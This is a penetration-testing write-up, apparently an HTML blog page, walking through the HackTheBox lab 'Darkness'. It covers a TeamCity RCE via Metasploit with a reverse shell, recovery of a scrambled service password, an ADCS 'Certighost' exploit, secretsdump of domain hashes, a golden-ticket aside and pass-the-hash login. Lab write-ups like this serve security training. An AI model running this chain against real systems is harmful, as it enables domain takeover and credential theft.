@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
+    <meta name="author" content="Darkstar">
+    <meta name="robots" content="index, follow">
+    <title>Hackthebox - Darkness - Walkthrough — Darkstar</title>
+    <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+    <script src="../../../assets/js/theme.js"></script>
+    <link rel="stylesheet" href="../../../assets/css/writeup.css">
+    <link rel="stylesheet" href="../../../assets/css/global.css">
+    <link rel="stylesheet" href="../../../assets/css/index.css">
+    <link rel="stylesheet" href="../../../assets/css/code.css">
+    <link rel="stylesheet" href="../../../assets/css/explain.css">
+
+    <script src="../../../assets/js/nav.js" defer></script>
+    <script src="../../../assets/js/footer.js" defer></script>
+    <script src="../../../assets/js/zoomer.js" defer></script>
+    <script src="../../../assets/js/writeup.js" defer></script>
+</head>
+<body>
+    <!-- Site header is injected by assets/js/nav.js -->
+    <main>
+        <article class="writeup">
+            <div class="lab-header">
+                <h1 class="lab-title">Hackthebox - Darkness - Walkthrough</h1>
+
+                <ul class="lab-meta">
+                    <li><strong>Date</strong> 2026-12-23</li>
+                    <li><strong>Platform</strong> HackTheBox</li>
+                    <li><strong>Difficulty</strong> Easy</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://app.hackthebox.com/machines/Darkness" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">Windows</span> <span class="tag">AD</span></li>
+                </ul>
+            </div>
+
+            <section class="writeup-section">
+                <h2 class="section-title">Reconnaissance</h2>
+
+                <h3>Lets start with an nmap scan:</h3>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -T4 -A darkness.htb</div>
+    <pre><code data-copy-content="PORT      STATE SERVICE       VERSION&#10;53/tcp    open  domain        Simple DNS Plus&#10;80/tcp    open  http          Microsoft IIS httpd 10.0&#10;|_http-server-header: Microsoft-IIS/10.0&#10;|_http-title: Did not follow redirect to http://darkness.htb/&#10;88/tcp    open  kerberos-sec  Microsoft Windows Kerberos&#10;135/tcp   open  msrpc         Microsoft Windows RPC&#10;139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn&#10;389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)&#10;| ssl-cert: Subject: &#10;| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS&#10;| Not valid before: 2026-11-26T02:45:45&#10;|_Not valid after:  2106-11-26T02:45:45&#10;|_ssl-date: TLS randomness does not represent time&#10;445/tcp   open  microsoft-ds?&#10;464/tcp   open  kpasswd5?&#10;593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0&#10;636/tcp   open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)&#10;|_ssl-date: TLS randomness does not represent time&#10;| ssl-cert: Subject: &#10;| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS&#10;| Not valid before: 2026-11-26T02:45:45&#10;|_Not valid after:  2106-11-26T02:45:45&#10;3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)&#10;| ssl-cert: Subject: &#10;| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS&#10;| Not valid before: 2026-11-26T02:45:45&#10;|_Not valid after:  2106-11-26T02:45:45&#10;|_ssl-date: TLS randomness does not represent time&#10;3269/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)&#10;|_ssl-date: TLS randomness does not represent time&#10;| ssl-cert: Subject: &#10;| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS&#10;| Not valid before: 2026-11-26T02:45:45&#10;|_Not valid after:  2106-11-26T02:45:45&#10;5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;|_http-title: Not Found&#10;9389/tcp  open  mc-nmf        .NET Message Framing&#10;49664/tcp open  msrpc         Microsoft Windows RPC&#10;49667/tcp open  msrpc         Microsoft Windows RPC&#10;49677/tcp open  msrpc         Microsoft Windows RPC&#10;49678/tcp open  ncacn_http    Microsoft Windows RPC over HTTP 1.0&#10;49682/tcp open  msrpc         Microsoft Windows RPC&#10;49730/tcp open  msrpc         Microsoft Windows RPC&#10;49739/tcp open  msrpc         Microsoft Windows RPC&#10;49759/tcp open  msrpc         Microsoft Windows RPC">PORT      STATE SERVICE       VERSION
+53/tcp    open  domain        Simple DNS Plus
+80/tcp    open  http          Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: Did not follow redirect to http://darkness.htb/
+88/tcp    open  kerberos-sec  Microsoft Windows Kerberos
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+|_ssl-date: TLS randomness does not represent time
+445/tcp   open  microsoft-ds?
+464/tcp   open  kpasswd5?
+593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+|_ssl-date: TLS randomness does not represent time
+3269/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: DARKNESS.HTB, Site: Default-First-Site-Name)
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: 
+| Subject Alternative Name: DNS:DC01.DARKNESS.HTB, DNS:DARKNESS.HTB, DNS:DARKNESS
+| Not valid before: 2026-11-26T02:45:45
+|_Not valid after:  2106-11-26T02:45:45
+5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+9389/tcp  open  mc-nmf        .NET Message Framing
+49664/tcp open  msrpc         Microsoft Windows RPC
+49667/tcp open  msrpc         Microsoft Windows RPC
+49677/tcp open  msrpc         Microsoft Windows RPC
+49678/tcp open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+49682/tcp open  msrpc         Microsoft Windows RPC
+49730/tcp open  msrpc         Microsoft Windows RPC
+49739/tcp open  msrpc         Microsoft Windows RPC
+49759/tcp open  msrpc         Microsoft Windows RPC</code></pre>
+</div>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Enumeration</h2>
+
+                <p>Visiting the page shows the name of the CEO:</p>
+                <img src="images/dustibusiness.png" class="lab-image zoomable" alt="">
+                <p>l.dustiness is a valid user. I chased after him for way too long by bruteforcing, null sessions, etc. I finally decided to enumerate the DNS. First by trying a zone transfer using "<b>dig axfr darkness.htb @targetip</b>", but this didn't yield results. So I enumerated the DNS over ldap using the following command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="ldapsearch -x -H ldap://darkness.htb -b &quot;DC=darkness.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=darkness,DC=htb&quot; -s onelevel &quot;(objectClass=dnsNode)&quot; dc name | grep 'dc:'">└─$ ldapsearch -x -H ldap://darkness.htb -b &quot;DC=darkness.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=darkness,DC=htb&quot; -s onelevel &quot;(objectClass=dnsNode)&quot; dc name | grep 'dc:'</code></pre>
+</div>
+                <img src="images/foundsubdomains.png" class="lab-image zoomable" alt="">
+                <p>I added the subdomain to the /etc/hosts file and headed to its webpage:</p>
+                <img src="images/webpage.png" class="lab-image zoomable" alt="">
+                <p>Version 2026.1.2 of TeamCity is running. This version is vulnerable to <a href="https://watchtowr.com/intelligence/jetbrains-teamcity-authentication-bypass-cve-2026-136858/" target="_blank" rel="noopener noreferrer">CVE-2026-136858</a>.<br>An authentication bypass vulnerability.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Exploitation</h2>
+
+                <p>We can use metasploit to exploit this vulnerability. To do so, start the metasploit console:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="msfconsole">└─$ msfconsole</code></pre>
+</div>
+                <p>Then in the msfconsole:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="use multi/http/jetbrains_teamcity_rce_cve_2026_63077">└─$ use multi/http/jetbrains_teamcity_rce_cve_2026_63077</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set RHOSTS devops-portal.darkness.htb">└─$ set RHOSTS devops-portal.darkness.htb</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set RPORT 80">└─$ set RPORT 80</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set VHOST devops-portal.darkness.htb">└─$ set VHOST devops-portal.darkness.htb</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set LHOST tun0">└─$ set LHOST tun0</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="run">└─$ run</code></pre>
+</div>
+                <p>It should land a shell as user <b>darkness</b>:</p>
+                <img src="images/wearethedarkness.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Post-Exploitation</h2>
+
+                <p>After further enumerating the system I come across: <b>PlatformEngineering_InfraScripts.xml</b>; a file sitting in the TeamCity config directory. It holds the scrambled password of "l.dustiness":</p>
+                <img src="images/srcambled_not_scrabble.png" class="lab-image zoomable" alt="">
+                <p>I found <a href="https://github.com/0xE2/teamcity-unscrambler" target="_blank" rel="noopener noreferrer">the following script</a> to descramble the scrambled password:</p>
+                <img src="images/found_ze_pazword.png" class="lab-image zoomable" alt="">
+                <p>We can now login over WinRM as user 'l.dustiness':</p>
+                <img src="images/who_iz_i-1.png" class="lab-image zoomable" alt="">
+                <p>The user flag is located on <span class="path">C:\Users\l.dustiness\Desktop</span></p>
+                <img src="images/firstFlag.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Privilege Escalation</h2>
+
+                <p>Looking at the output of the command below, we can see that the <b>EDITF_ENABLECHASECLIENTDC</b> flag is enabled on the DARKNESS-CA Certificate Authority (bit 0x100000 in EditFlags). This flag makes the CA vulnerable to CVE-2026-54121, also known as Certighost.</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="certutil -getreg policy\EditFlags">└─$ certutil -getreg policy\EditFlags</code></pre>
+</div>
+                <img src="images/thisistheclue.png" class="lab-image zoomable" alt="">
+                <p>I found the following <a href="https://raw.githubusercontent.com/aniqfakhrul/CVE-2026-54121/refs/heads/main/certighost.py" target="_blank" rel="noopener noreferrer">proof of concept</a>. I also highly recommend reading the following <a href="https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26" target="_blank" rel="noopener noreferrer">article</a> to exploit the vulnerability, it is what I used as well! Without further ado, let's get to business. We obtain the DC hash which will be stored in a ccache file:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo faketime &quot;$(net time -S darkness.htb)&quot; python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7m3np9qx2vw' --dc-ip 10.129.243.243">└─$ sudo faketime &quot;$(net time -S darkness.htb)&quot; python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7m3np9qx2vw' --dc-ip 10.129.243.243</code></pre>
+</div>
+                <div class="re-block">
+    <div class="re-label">Note</div>
+    <p>We use <b>faketime</b> to prevent kerberos from throwing a "clock skew too great" error.</p>
+</div>
+                <img src="images/gottheccash.png" class="lab-image zoomable" alt="">
+                <p>We now store the location of the ccache file in KRB5CCNAME for the upcoming command to use:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="export KRB5CCNAME=$(pwd)/dc01.ccache">└─$ export KRB5CCNAME=$(pwd)/dc01.ccache</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="faketime &quot;$(net time -S darkness.htb)&quot; impacket-secretsdump -k -no-pass -dc-ip 10.129.243.243 -just-dc-user 'Administrator' 'darkness.htb/DC01$@dc01.darkness.htb'">└─$ faketime &quot;$(net time -S darkness.htb)&quot; impacket-secretsdump -k -no-pass -dc-ip 10.129.243.243 -just-dc-user 'Administrator' 'darkness.htb/DC01$@dc01.darkness.htb'</code></pre>
+</div>
+                <img src="images/GotAdminNTLM.png" class="lab-image zoomable" alt="">
+                <p>It extracted the Administrator's NTLM hash which we can leverage to login as Administrator directly.<br>
+Note that I used "<b>-just-dc-user 'Administrator'</b>", you can also use "<b>-just-dc-user 'krbtgt'</b>" which extracts the krbtgt NTLM hash which can be used to create a <b>golden ticket</b> which basically gives you access to any user and service.</p>
+                <p>We can now, however, continue and log in as Administrator:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i darkness.htb -u 'Administrator' -H HASH_HERE">└─$ evil-winrm -i darkness.htb -u 'Administrator' -H HASH_HERE</code></pre>
+</div>
+                <p>And retreive the last flag:</p>
+                <img src="images/whoopwhoopgotrootroot.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Conclusion</h2>
+
+                <p>I'm not entirely sure whether this room should really be labled as "easy", but that might as well just be my limited knowledge. I enjoyed this room anyway, I hope you did too. Have a nice rest of your day.</p>
+            </section>
+        </article>
+    </main>
+
+    <footer>
+        Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
+    </footer>
+</body>
+</html>
